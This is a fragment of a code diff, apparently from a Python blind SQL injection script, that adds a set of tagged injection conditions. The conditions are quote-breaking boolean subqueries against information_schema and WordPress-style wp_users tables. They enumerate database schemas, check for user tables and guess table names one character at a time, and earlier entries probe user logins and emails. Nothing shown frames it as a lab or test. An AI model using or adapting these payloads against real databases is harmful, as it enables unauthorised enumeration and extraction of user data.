@@ -24,6 +24,13 @@ C={
      ("wpuser_bob","(SELECT user_login FROM seeds.wp_users WHERE ID=1)='bob"),
      ("wpemail","(SELECT user_email FROM seeds.wp_users WHERE ID=1) LIKE 'bob%"),
      ("ntab","(SELECT COUNT(*) FROM information_schema.tables WHERE table_schema=database())>50")],
+"R":[("wpseeds1","(SELECT COUNT(*) FROM information_schema.tables WHERE table_schema='seeds_1' AND table_name='wp_users')>0 AND '1"),
+     ("wpschema_seeds","(SELECT table_schema FROM information_schema.tables WHERE table_name='wp_users' LIMIT 1)='seeds"),
+     ("users_tbl","(SELECT COUNT(*) FROM information_schema.tables WHERE table_schema='seeds_1' AND table_name='users')>0 AND '1"),
+     ("c1_s","(SELECT SUBSTR(table_name FROM 1 FOR 1) FROM information_schema.tables WHERE table_schema='seeds_1' AND table_name LIKE '%\\_config' LIMIT 1)='s"),
+     ("c1_w","(SELECT SUBSTR(table_name FROM 1 FOR 1) FROM information_schema.tables WHERE table_schema='seeds_1' AND table_name LIKE '%\\_config' LIMIT 1)='w"),
+     ("c1_c","(SELECT SUBSTR(table_name FROM 1 FOR 1) FROM information_schema.tables WHERE table_schema='seeds_1' AND table_name LIKE '%\\_config' LIMIT 1)='c"),
+     ("c1_t","(SELECT SUBSTR(table_name FROM 1 FOR 1) FROM information_schema.tables WHERE table_schema='seeds_1' AND table_name LIKE '%\\_config' LIMIT 1)='t")],
 }
 out={"slice":sl,"res":{}}
 for tag,cond in C[sl]:
